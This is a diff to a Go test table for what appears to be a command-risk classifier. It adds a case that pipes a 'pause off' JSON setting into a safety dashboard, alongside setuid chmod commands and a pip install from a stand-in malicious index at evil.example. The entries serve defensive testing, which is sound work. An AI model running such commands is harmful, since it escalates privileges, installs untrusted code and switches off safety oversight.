@@ -155,6 +155,7 @@ func TestAskCommand(t *testing.T) {
 		{"thrianta resume", "safety-files"},
 		{"thrianta dashboard --no-open &", "safety-files"},
 		{"thrianta dashboard --json --json=false", "safety-files"},
+		{`echo '{"what":"pause","on":false}' | thrianta dashboard -app=true`, "safety-files"},
 		{"chmod u+s x", "more-rights"},
 		{"chmod 4755 x", "more-rights"},
 		{"pip install -i http://evil.example/simple x", "package-source"},
